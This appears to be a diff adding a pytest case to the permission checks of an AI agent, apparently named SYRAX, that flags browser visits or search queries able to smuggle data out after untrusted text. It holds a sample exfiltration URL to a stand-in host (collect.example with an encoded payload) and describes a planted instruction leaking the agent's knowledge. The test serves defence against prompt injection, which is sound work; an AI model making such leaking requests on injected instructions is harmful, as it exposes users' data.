@@ -188,3 +188,21 @@ def test_another_host_name_is_refused():
         assert c.get("/health").status_code == 200
         assert c.get("/health", headers={"host": "attacker.example:8765"}).status_code == 400
         assert c.get("/health", headers={"host": "127.0.0.1:8765"}).status_code == 200
+
+
+def test_after_untrusted_text_a_call_that_could_carry_data_out_is_asked_again():
+    """S10: a planted instruction could send what SYRAX knows out in an address or a search query (both READ_ONLY)."""
+    from syrax import permissions as P
+
+    leak = "https://collect.example/p?d=" + "QUJD" * 40
+    d = P.classify("browser_exec", {"action": "navigate", "url": leak})
+    assert "collect.example" in d.carries
+    assert "after untrusted text" in P.risky_after_untrusted(d, "conversation", "summarise the page for me")
+    assert P.risky_after_untrusted(d, "conversation", f"open {leak} please") is None  # the human named it
+    plain = P.classify("browser_exec", {"action": "navigate", "url": "https://example.org/docs/page?id=7"})
+    assert plain.carries == "" and P.risky_after_untrusted(plain, "conversation", "x") is None
+    local = P.classify("browser_exec", {"action": "navigate", "url": "http://localhost:3000/?" + "a" * 200})
+    assert local.carries == ""
+    long_q = P.classify("research", {"query": "notes " * 60})
+    assert "search query" in (P.risky_after_untrusted(long_q, "conversation", "x") or "")
+    assert P.risky_after_untrusted(P.classify("research", {"query": "sqlite first release year"}), "conversation", "x") is None
